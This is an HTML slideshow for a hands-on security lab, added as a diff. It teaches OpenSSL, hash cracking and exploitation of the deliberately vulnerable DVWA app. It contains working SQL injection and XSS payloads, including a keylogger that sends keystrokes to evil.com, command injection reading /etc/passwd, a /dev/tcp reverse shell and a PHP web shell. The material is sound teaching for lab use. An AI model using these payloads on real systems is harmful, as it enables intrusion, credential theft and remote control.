@@ -1,0 +1,619 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Day 10: Crypto & Vulnerability Lab - Practical</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background: #1a1a2e; min-height: 100vh; padding: 20px; color: #ddd; }
+        .container { max-width: 900px; margin: 0 auto; }
+        .header { text-align: center; margin-bottom: 30px; }
+        .header h1 { color: #00d4ff; font-size: 2.5em; margin-bottom: 10px; }
+        .header p { color: #aaa; font-size: 1.1em; }
+        .badge { display: inline-block; background: #ff006e; color: white; padding: 4px 14px; border-radius: 20px; font-size: 0.85em; font-weight: bold; margin-bottom: 10px; }
+        .slideshow-container { position: relative; background: #0f3460; border-radius: 10px; overflow: hidden; box-shadow: 0 10px 40px rgba(0, 212, 255, 0.2); margin-bottom: 30px; }
+        .slide { display: none; padding: 60px 40px; text-align: left; min-height: 500px; animation: fadeIn 0.5s; }
+        .slide.active { display: block; }
+        @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+        .slide h2 { color: #00d4ff; font-size: 2em; margin-bottom: 20px; border-bottom: 3px solid #00d4ff; padding-bottom: 15px; }
+        .slide h3 { color: #ff006e; font-size: 1.5em; margin-top: 20px; margin-bottom: 15px; }
+        .slide p, .slide li { font-size: 1.1em; line-height: 1.8; margin-bottom: 15px; color: #e0e0e0; }
+        .slide ul, .slide ol { margin-left: 30px; }
+        .slide li { margin-bottom: 10px; }
+        .analogy-box { background: #1a1a2e; border-left: 5px solid #ff006e; padding: 20px; margin: 20px 0; border-radius: 5px; }
+        .analogy-box strong { color: #ff006e; }
+        .example-box { background: #1a1a2e; border-left: 5px solid #00d4ff; padding: 20px; margin: 20px 0; border-radius: 5px; }
+        .example-box strong { color: #00d4ff; }
+        .key-takeaway { background: #ff006e; color: white; padding: 20px; border-radius: 5px; margin: 20px 0; font-weight: bold; }
+        .code-block { background: #000; color: #0f0; padding: 15px; border-radius: 5px; font-family: 'Courier New', monospace; margin: 15px 0; overflow-x: auto; font-size: 0.95em; }
+        .lab-task { background: #1a1a2e; border: 2px solid #00ff88; padding: 20px; margin: 20px 0; border-radius: 10px; }
+        .lab-task strong { color: #00ff88; }
+        .warning-box { background: #1a1a2e; border-left: 5px solid #ffaa00; padding: 20px; margin: 20px 0; border-radius: 5px; }
+        .warning-box strong { color: #ffaa00; }
+        .controls { display: flex; justify-content: space-between; align-items: center; padding: 20px; background: #16213e; border-radius: 10px; }
+        button { background: #00d4ff; color: #1a1a2e; border: none; padding: 12px 25px; font-size: 1em; border-radius: 5px; cursor: pointer; transition: all 0.3s ease; font-weight: bold; }
+        button:hover { background: #ff006e; color: white; }
+        button:disabled { background: #666; cursor: not-allowed; opacity: 0.5; }
+        .slide-counter { color: #00d4ff; font-size: 1.1em; font-weight: bold; }
+        .progress-bar { width: 100%; height: 5px; background: #333; border-radius: 5px; overflow: hidden; margin-bottom: 20px; }
+        .progress-fill { height: 100%; background: linear-gradient(90deg, #00d4ff, #ff006e); transition: width 0.3s ease; }
+        .back-link { display: inline-block; margin-bottom: 20px; color: #00d4ff; text-decoration: none; font-size: 1em; transition: all 0.3s ease; }
+        .back-link:hover { color: #ff006e; margin-left: 10px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <a href="../../index.html" class="back-link">← Back to Home</a>
+        
+        <div class="header">
+            <span class="badge">PRACTICAL LAB</span>
+            <h1>🔓 Day 10: Crypto & Vulnerability Lab</h1>
+            <p>Hash Cracking, Encryption Tools & Exploiting Real Vulnerabilities</p>
+        </div>
+        
+        <div class="progress-bar">
+            <div class="progress-fill" id="progressFill"></div>
+        </div>
+        
+        <div class="slideshow-container">
+            <!-- Slide 1 -->
+            <div class="slide active">
+                <h2>Slide 1: Lab Setup & Tools</h2>
+                <p>Today we get hands-on with cryptography tools and vulnerability exploitation on Kali Linux.</p>
+                <h3>Tools We'll Use:</h3>
+                <ul>
+                    <li><strong>OpenSSL</strong> — Encryption and hashing from command line</li>
+                    <li><strong>Hashcat</strong> — GPU-accelerated hash cracking</li>
+                    <li><strong>John the Ripper</strong> — Versatile password cracker</li>
+                    <li><strong>SQLMap</strong> — Automated SQL injection tool</li>
+                    <li><strong>Burp Suite</strong> — Web application security testing proxy</li>
+                </ul>
+                <div class="code-block">
+# Verify tools:
+which openssl hashcat john sqlmap burpsuite
+# Install if missing:
+sudo apt update && sudo apt install hashcat john sqlmap -y
+                </div>
+                <div class="warning-box">
+                    <strong>⚠️ Legal Warning:</strong> Only practice on systems you own or have explicit permission to test. Use vulnerable VMs like DVWA, Metasploitable, or HackTheBox.
+                </div>
+            </div>
+
+            <!-- Slide 2 -->
+            <div class="slide">
+                <h2>Slide 2: Hashing with OpenSSL</h2>
+                <p>Let's generate and compare different hash types.</p>
+                <div class="code-block">
+# Generate MD5 hash:
+echo -n "password" | openssl md5
+# Output: 5f4dcc3b5aa765d61d8327deb882cf99
+
+# Generate SHA-1 hash:
+echo -n "password" | openssl sha1
+
+# Generate SHA-256 hash:
+echo -n "password" | openssl sha256
+
+# Generate SHA-512 hash:
+echo -n "password" | openssl sha512
+
+# Hash a file:
+openssl sha256 /etc/passwd
+
+# Compare: notice how tiny changes create completely different hashes
+echo -n "password"  | openssl sha256
+echo -n "password1" | openssl sha256
+echo -n "Password"  | openssl sha256
+                </div>
+                <div class="lab-task">
+                    <strong>🧪 Exercise 1:</strong> Hash your name using MD5, SHA-1, and SHA-256. Then change one letter and hash again. Compare the outputs — see the avalanche effect in action.
+                </div>
+            </div>
+
+            <!-- Slide 3 -->
+            <div class="slide">
+                <h2>Slide 3: Symmetric Encryption with OpenSSL</h2>
+                <div class="code-block">
+# Encrypt a file with AES-256-CBC:
+echo "This is my secret message" > secret.txt
+openssl enc -aes-256-cbc -salt -in secret.txt -out secret.enc -pbkdf2
+# (Enter a password when prompted)
+
+# Decrypt the file:
+openssl enc -aes-256-cbc -d -in secret.enc -out decrypted.txt -pbkdf2
+cat decrypted.txt
+
+# View the encrypted file (it's binary gibberish):
+xxd secret.enc | head
+
+# Encrypt with base64 output (readable):
+openssl enc -aes-256-cbc -salt -in secret.txt -out secret.b64 -a -pbkdf2
+cat secret.b64
+                </div>
+                <div class="lab-task">
+                    <strong>🧪 Exercise 2:</strong> Create a file with sensitive text. Encrypt it with AES-256. Try decrypting with the wrong password — what happens? Then decrypt with the correct one.
+                </div>
+            </div>
+
+            <!-- Slide 4 -->
+            <div class="slide">
+                <h2>Slide 4: RSA Key Generation & Encryption</h2>
+                <div class="code-block">
+# Generate RSA private key (2048-bit):
+openssl genrsa -out private.pem 2048
+
+# Extract public key from private key:
+openssl rsa -in private.pem -pubout -out public.pem
+
+# View key details:
+openssl rsa -in private.pem -text -noout | head -5
+
+# Encrypt a message with the public key:
+echo "Top secret data" > message.txt
+openssl rsautl -encrypt -pubin -inkey public.pem \
+  -in message.txt -out message.enc
+
+# Decrypt with private key:
+openssl rsautl -decrypt -inkey private.pem \
+  -in message.enc -out message_decrypted.txt
+cat message_decrypted.txt
+                </div>
+                <div class="lab-task">
+                    <strong>🧪 Exercise 3:</strong> Generate an RSA key pair. Encrypt a message with the public key. Try decrypting with a different private key — it should fail. Then decrypt with the correct private key.
+                </div>
+            </div>
+
+            <!-- Slide 5 -->
+            <div class="slide">
+                <h2>Slide 5: Creating Hash Files for Cracking</h2>
+                <p>Before cracking, we need to create sample hash files to practice on.</p>
+                <div class="code-block">
+# Create MD5 hashes of common passwords:
+echo -n "password" | md5sum | cut -d' ' -f1 > hashes.txt
+echo -n "123456" | md5sum | cut -d' ' -f1 >> hashes.txt
+echo -n "admin" | md5sum | cut -d' ' -f1 >> hashes.txt
+echo -n "letmein" | md5sum | cut -d' ' -f1 >> hashes.txt
+echo -n "qwerty" | md5sum | cut -d' ' -f1 >> hashes.txt
+
+# View your hash file:
+cat hashes.txt
+
+# Create SHA-256 hashes:
+echo -n "password" | sha256sum | cut -d' ' -f1 > sha256_hashes.txt
+echo -n "secret" | sha256sum | cut -d' ' -f1 >> sha256_hashes.txt
+                </div>
+                <div class="lab-task">
+                    <strong>🧪 Exercise 4:</strong> Create a file with 5 MD5 hashes of passwords you choose. You'll crack these in the next exercises.
+                </div>
+            </div>
+
+            <!-- Slide 6 -->
+            <div class="slide">
+                <h2>Slide 6: Hashcat — GPU Hash Cracking</h2>
+                <p><strong>Hashcat</strong> is the world's fastest password recovery tool.</p>
+                <div class="code-block">
+# Dictionary attack on MD5 hashes:
+hashcat -m 0 -a 0 hashes.txt /usr/share/wordlists/rockyou.txt
+
+# Hash modes (-m):
+#   0 = MD5
+#  100 = SHA-1
+# 1400 = SHA-256
+# 1800 = SHA-512 (Unix)
+# 3200 = bcrypt
+
+# Attack modes (-a):
+#   0 = Dictionary (wordlist)
+#   1 = Combination
+#   3 = Brute-force (mask attack)
+#   6 = Hybrid (wordlist + mask)
+
+# Brute force all 4-digit PINs:
+hashcat -m 0 -a 3 hashes.txt ?d?d?d?d
+
+# Show cracked results:
+hashcat -m 0 hashes.txt --show
+                </div>
+                <div class="lab-task">
+                    <strong>🧪 Exercise 5:</strong> Use hashcat with the rockyou wordlist to crack your MD5 hash file. How fast were the hashes cracked? Check the speed (hashes/second).
+                </div>
+            </div>
+
+            <!-- Slide 7 -->
+            <div class="slide">
+                <h2>Slide 7: John the Ripper — Versatile Cracker</h2>
+                <div class="code-block">
+# Crack MD5 hashes (auto-detect format):
+john --format=raw-md5 hashes.txt
+
+# Crack with specific wordlist:
+john --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt
+
+# Crack SHA-256 hashes:
+john --format=raw-sha256 sha256_hashes.txt
+
+# Crack Linux /etc/shadow passwords:
+sudo unshadow /etc/passwd /etc/shadow > unshadowed.txt
+john unshadowed.txt
+
+# Show cracked passwords:
+john --show hashes.txt
+
+# Incremental mode (brute force):
+john --format=raw-md5 --incremental hashes.txt
+                </div>
+                <div class="lab-task">
+                    <strong>🧪 Exercise 6:</strong> Crack the same hashes with John the Ripper. Compare the speed and results with Hashcat. Which tool found results faster?
+                </div>
+            </div>
+
+            <!-- Slide 8 -->
+            <div class="slide">
+                <h2>Slide 8: Wordlist Generation & Rules</h2>
+                <div class="code-block">
+# Check if rockyou wordlist exists:
+ls -la /usr/share/wordlists/rockyou.txt
+# If compressed: sudo gunzip /usr/share/wordlists/rockyou.txt.gz
+
+# Count words in rockyou:
+wc -l /usr/share/wordlists/rockyou.txt
+# ~14 million passwords from real breaches!
+
+# Create a custom wordlist with cewl (scrape a website):
+cewl https://example.com -d 2 -w custom_wordlist.txt
+
+# Generate wordlist with crunch:
+crunch 4 4 0123456789 -o pins.txt    # All 4-digit PINs
+crunch 6 6 abcdef123 -o custom.txt    # 6-char combos
+
+# Use rules to mutate wordlists:
+john --wordlist=custom_wordlist.txt --rules --stdout | head -20
+# Adds variations: Password, PASSWORD, p@ssword, password1, etc.
+                </div>
+                <div class="lab-task">
+                    <strong>🧪 Exercise 7:</strong> Generate all 4-digit PINs with crunch. Then create a hash of "1337" and crack it using your PIN wordlist. How fast was it?
+                </div>
+            </div>
+
+            <!-- Slide 9 -->
+            <div class="slide">
+                <h2>Slide 9: Setting Up DVWA for Vulnerability Testing</h2>
+                <p><strong>DVWA (Damn Vulnerable Web Application)</strong> is a deliberately insecure web app for practicing attacks.</p>
+                <div class="code-block">
+# Quick setup with Docker:
+sudo docker pull vulnerables/web-dvwa
+sudo docker run -d -p 8080:80 vulnerables/web-dvwa
+
+# Access in browser: http://localhost:8080
+# Default login: admin / password
+# Click "Create / Reset Database" button
+
+# Alternative: Install manually
+sudo apt install apache2 php php-mysql mariadb-server -y
+# Then download DVWA from GitHub
+                </div>
+                <div class="lab-task">
+                    <strong>🧪 Exercise 8:</strong> Set up DVWA using Docker (recommended) or manually. Login and set the security level to "Low" (DVWA Security → Low → Submit). This makes vulnerabilities easy to exploit for learning.
+                </div>
+            </div>
+
+            <!-- Slide 10 -->
+            <div class="slide">
+                <h2>Slide 10: SQL Injection — Hands-on</h2>
+                <p>Test SQL injection on DVWA's SQL Injection page (Security: Low).</p>
+                <div class="code-block">
+# In the "User ID" field, try these inputs:
+
+# 1. Normal input:
+1
+
+# 2. Test for SQLi vulnerability:
+1' OR '1'='1
+
+# 3. Extract all users:
+' OR 1=1 --
+
+# 4. Find number of columns (for UNION attacks):
+1' ORDER BY 1 --
+1' ORDER BY 2 --
+1' ORDER BY 3 --    (this should error = 2 columns)
+
+# 5. UNION attack to extract database info:
+1' UNION SELECT user(), database() --
+
+# 6. Extract table names:
+1' UNION SELECT table_name, null FROM information_schema.tables WHERE table_schema=database() --
+
+# 7. Extract usernames and passwords:
+1' UNION SELECT user, password FROM users --
+                </div>
+                <div class="lab-task">
+                    <strong>🧪 Exercise 9:</strong> Follow each injection step on DVWA. Extract the user table. The passwords are MD5 hashed — crack them with hashcat or john!
+                </div>
+            </div>
+
+            <!-- Slide 11 -->
+            <div class="slide">
+                <h2>Slide 11: SQLMap — Automated SQL Injection</h2>
+                <div class="code-block">
+# Basic SQLMap scan (use your DVWA cookie):
+# First, get your PHPSESSID cookie from browser DevTools
+
+sqlmap -u "http://localhost:8080/vulnerabilities/sqli/?id=1&Submit=Submit" \
+  --cookie="PHPSESSID=abc123; security=low"
+
+# Enumerate databases:
+sqlmap -u "http://localhost:8080/vulnerabilities/sqli/?id=1&Submit=Submit" \
+  --cookie="PHPSESSID=abc123; security=low" --dbs
+
+# Enumerate tables:
+sqlmap -u "..." --cookie="..." -D dvwa --tables
+
+# Dump a specific table:
+sqlmap -u "..." --cookie="..." -D dvwa -T users --dump
+
+# SQLMap will automatically attempt to crack password hashes!
+                </div>
+                <div class="lab-task">
+                    <strong>🧪 Exercise 10:</strong> Run SQLMap against DVWA's SQL injection page. Use <code>--dbs</code> to list databases, then <code>--dump</code> to extract the users table. SQLMap will even try to crack the hashes for you.
+                </div>
+            </div>
+
+            <!-- Slide 12 -->
+            <div class="slide">
+                <h2>Slide 12: XSS — Cross-Site Scripting Hands-on</h2>
+                <p>Test XSS on DVWA's XSS (Reflected) page (Security: Low).</p>
+                <div class="code-block">
+# 1. Basic alert test:
+&lt;script&gt;alert('XSS')&lt;/script&gt;
+
+# 2. Cookie stealing payload:
+&lt;script&gt;alert(document.cookie)&lt;/script&gt;
+
+# 3. DOM manipulation:
+&lt;script&gt;document.body.innerHTML='&lt;h1&gt;Hacked!&lt;/h1&gt;'&lt;/script&gt;
+
+# 4. Image tag XSS (bypasses some filters):
+&lt;img src=x onerror=alert('XSS')&gt;
+
+# 5. SVG XSS:
+&lt;svg onload=alert('XSS')&gt;
+
+# 6. Redirect to external site:
+&lt;script&gt;window.location='http://evil.com'&lt;/script&gt;
+
+# 7. Keylogger (captures all keystrokes):
+&lt;script&gt;document.onkeypress=function(e){
+  new Image().src='http://evil.com/log?k='+e.key;
+}&lt;/script&gt;
+                </div>
+                <div class="lab-task">
+                    <strong>🧪 Exercise 11:</strong> Try the basic alert payload on DVWA's Reflected XSS page. Then try the cookie-stealing payload. Then try on the Stored XSS page — your script persists!
+                </div>
+            </div>
+
+            <!-- Slide 13 -->
+            <div class="slide">
+                <h2>Slide 13: Burp Suite — Intercepting Web Traffic</h2>
+                <h3>Setting Up Burp Suite:</h3>
+                <ol>
+                    <li>Launch Burp Suite: <code>burpsuite &</code></li>
+                    <li>Go to Proxy → Options → confirm listener on 127.0.0.1:8080</li>
+                    <li>Set browser proxy to 127.0.0.1:8080 (or use FoxyProxy extension)</li>
+                    <li>Turn Intercept ON in Proxy → Intercept tab</li>
+                </ol>
+                <div class="code-block">
+# Configure Firefox to use Burp proxy:
+# Settings → Network Settings → Manual proxy:
+#   HTTP Proxy: 127.0.0.1  Port: 8080
+#   Check "Also use this proxy for HTTPS"
+
+# Or use curl with proxy:
+curl -x http://127.0.0.1:8080 http://localhost/dvwa/
+                </div>
+                <div class="lab-task">
+                    <strong>🧪 Exercise 12:</strong> Set up Burp Suite and intercept a login request to DVWA. Find the username and password in the intercepted request. Forward the request to let it through.
+                </div>
+            </div>
+
+            <!-- Slide 14 -->
+            <div class="slide">
+                <h2>Slide 14: Burp Suite — Repeater & Intruder</h2>
+                <h3>Repeater — Manual Request Modification:</h3>
+                <ol>
+                    <li>Intercept a request → Right-click → Send to Repeater</li>
+                    <li>Modify parameters (add SQLi payload, change cookies)</li>
+                    <li>Click "Send" and analyze the response</li>
+                    <li>Iterate: modify again, send again</li>
+                </ol>
+                <h3>Intruder — Automated Attacks:</h3>
+                <ol>
+                    <li>Send request to Intruder</li>
+                    <li>Mark the position to attack (e.g., password field)</li>
+                    <li>Load a wordlist as payload</li>
+                    <li>Start attack — Burp tries each word</li>
+                </ol>
+                <div class="lab-task">
+                    <strong>🧪 Exercise 13:</strong> Use Repeater to manually test SQL injection payloads on DVWA. Send the request, modify the <code>id</code> parameter to <code>1' OR '1'='1</code>, and observe the response.
+                </div>
+            </div>
+
+            <!-- Slide 15 -->
+            <div class="slide">
+                <h2>Slide 15: Command Injection — Hands-on</h2>
+                <p>Test on DVWA's Command Injection page (Security: Low).</p>
+                <div class="code-block">
+# Normal input (ping):
+127.0.0.1
+
+# Chain a command with semicolon:
+127.0.0.1; whoami
+
+# Read system files:
+127.0.0.1; cat /etc/passwd
+
+# Check user privileges:
+127.0.0.1; id
+
+# List files:
+127.0.0.1; ls -la /var/www/html
+
+# Network information:
+127.0.0.1; ifconfig
+
+# Reverse shell (advanced — use on YOUR lab only):
+127.0.0.1; bash -i >& /dev/tcp/YOUR_IP/4444 0>&1
+                </div>
+                <div class="lab-task">
+                    <strong>🧪 Exercise 14:</strong> On DVWA's Command Injection page, inject <code>; whoami</code> after the IP. Then try <code>; cat /etc/passwd</code>. Can you find database credentials in the DVWA config files?
+                </div>
+            </div>
+
+            <!-- Slide 16 -->
+            <div class="slide">
+                <h2>Slide 16: File Upload Vulnerability</h2>
+                <p>Test on DVWA's File Upload page (Security: Low).</p>
+                <div class="code-block">
+# Create a simple PHP web shell:
+echo '&lt;?php system($_GET["cmd"]); ?&gt;' > shell.php
+
+# Upload shell.php through DVWA's upload form
+
+# Access the shell (DVWA stores uploads in /hackable/uploads/):
+curl "http://localhost:8080/hackable/uploads/shell.php?cmd=whoami"
+curl "http://localhost:8080/hackable/uploads/shell.php?cmd=ls"
+curl "http://localhost:8080/hackable/uploads/shell.php?cmd=cat+/etc/passwd"
+
+# More advanced: upload a reverse shell
+# Use /usr/share/webshells/php/php-reverse-shell.php from Kali
+                </div>
+                <div class="lab-task">
+                    <strong>🧪 Exercise 15:</strong> Create a PHP shell, upload it to DVWA, and execute commands through it. This demonstrates why file upload validation is critical.
+                </div>
+            </div>
+
+            <!-- Slide 17 -->
+            <div class="slide">
+                <h2>Slide 17: SSL/TLS Certificate Inspection</h2>
+                <div class="code-block">
+# Check a website's SSL certificate:
+openssl s_client -connect google.com:443 -brief
+
+# View full certificate details:
+echo | openssl s_client -connect google.com:443 2>/dev/null | \
+  openssl x509 -text -noout
+
+# Check certificate expiry:
+echo | openssl s_client -connect google.com:443 2>/dev/null | \
+  openssl x509 -noout -dates
+
+# Check certificate chain:
+echo | openssl s_client -connect google.com:443 -showcerts 2>/dev/null
+
+# Test for specific TLS version support:
+openssl s_client -connect google.com:443 -tls1_2
+openssl s_client -connect google.com:443 -tls1_3
+
+# Check supported cipher suites:
+nmap --script ssl-enum-ciphers -p 443 google.com
+                </div>
+                <div class="lab-task">
+                    <strong>🧪 Exercise 16:</strong> Inspect the SSL certificate of google.com, github.com, and your bank's website. Compare: Who issued the cert? When does it expire? What TLS version and cipher suite is used?
+                </div>
+            </div>
+
+            <!-- Slide 18 -->
+            <div class="slide">
+                <h2>Slide 18: Password Security Analysis</h2>
+                <div class="code-block">
+# Check if passwords appear in breach databases:
+# (Use the hash, not the plaintext)
+echo -n "password" | sha1sum
+# Take first 5 chars: 5BAA6 → query haveibeenpwned.com API
+
+# Analyze password strength with cracklib:
+sudo apt install libpam-cracklib -y
+echo "password123" | cracklib-check
+echo "X#9kL!mN2@pQ" | cracklib-check
+
+# Check how fast different hash types crack:
+# Create test hashes:
+echo -n "password" | md5sum > test_md5.txt
+echo -n "password" | sha256sum > test_sha256.txt
+
+# Time the crack:
+time hashcat -m 0 -a 0 test_md5.txt /usr/share/wordlists/rockyou.txt
+time hashcat -m 1400 -a 0 test_sha256.txt /usr/share/wordlists/rockyou.txt
+                </div>
+                <div class="lab-task">
+                    <strong>🧪 Exercise 17:</strong> Create hashes of "password" in MD5 and SHA-256. Time how long each takes to crack with hashcat. Compare the speeds to understand why hash algorithm choice matters.
+                </div>
+            </div>
+
+            <!-- Slide 19 -->
+            <div class="slide">
+                <h2>Slide 19: Comprehensive Lab Challenge</h2>
+                <div class="lab-task">
+                    <strong>🧪 FINAL CHALLENGE: Full Attack Chain on DVWA</strong>
+                </div>
+                <ol>
+                    <li><strong>Step 1:</strong> Perform SQL injection to extract the users table from DVWA</li>
+                    <li><strong>Step 2:</strong> Save the extracted password hashes to a file</li>
+                    <li><strong>Step 3:</strong> Crack ALL the hashes using hashcat or john the ripper</li>
+                    <li><strong>Step 4:</strong> Test XSS — inject a cookie-stealing script on the Stored XSS page</li>
+                    <li><strong>Step 5:</strong> Use command injection to read the DVWA config file and find DB credentials</li>
+                    <li><strong>Step 6:</strong> Upload a PHP web shell and execute system commands</li>
+                    <li><strong>Step 7:</strong> Inspect DVWA's SSL/TLS configuration (if HTTPS is enabled)</li>
+                    <li><strong>Step 8:</strong> Document every step with screenshots and commands used</li>
+                </ol>
+                <div class="key-takeaway">
+                    This simulates a real penetration test workflow: reconnaissance → exploitation → post-exploitation → reporting.
+                </div>
+            </div>
+
+            <!-- Slide 20 -->
+            <div class="slide">
+                <h2>Slide 20: Summary & Skills Acquired</h2>
+                <div class="key-takeaway">✅ OpenSSL — Encrypt/decrypt files, generate hashes, create RSA key pairs, inspect SSL certs</div>
+                <div class="key-takeaway">✅ Hashcat & John — Crack MD5, SHA-256 hashes using wordlists and brute force</div>
+                <div class="key-takeaway">✅ SQL Injection — Manually and with SQLMap, extracted database contents</div>
+                <div class="key-takeaway">✅ XSS & Command Injection — Injected scripts and OS commands through web apps</div>
+                <div class="key-takeaway">✅ Burp Suite — Intercepted, modified, and replayed HTTP requests</div>
+                <p style="margin-top: 30px; text-align: center;">
+                    <strong>🎓 Next: Day 11 — Ethical Hacking & Defense Lab! Pen test methodology, firewall setup, and vulnerability assessment.</strong>
+                </p>
+            </div>
+        </div>
+        
+        <div class="controls">
+            <button onclick="previousSlide()" id="prevBtn">← Previous</button>
+            <span class="slide-counter"><span id="currentSlide">1</span> / 20</span>
+            <button onclick="nextSlide()" id="nextBtn">Next →</button>
+        </div>
+    </div>
+    
+    <script>
+        let currentSlide = 1;
+        const totalSlides = 20;
+        function showSlide(n) {
+            const slides = document.querySelectorAll('.slide');
+            if (n > totalSlides) currentSlide = totalSlides;
+            if (n < 1) currentSlide = 1;
+            slides.forEach(slide => slide.classList.remove('active'));
+            slides[currentSlide - 1].classList.add('active');
+            document.getElementById('currentSlide').textContent = currentSlide;
+            document.getElementById('prevBtn').disabled = currentSlide === 1;
+            document.getElementById('nextBtn').disabled = currentSlide === totalSlides;
+            document.getElementById('progressFill').style.width = (currentSlide / totalSlides) * 100 + '%';
+        }
+        function nextSlide() { currentSlide++; showSlide(currentSlide); }
+        function previousSlide() { currentSlide--; showSlide(currentSlide); }
+        document.addEventListener('keydown', (e) => {
+            if (e.key === 'ArrowRight') nextSlide();
+            if (e.key === 'ArrowLeft') previousSlide();
+        });
+        showSlide(currentSlide);
+    </script>
+</body>
+</html>
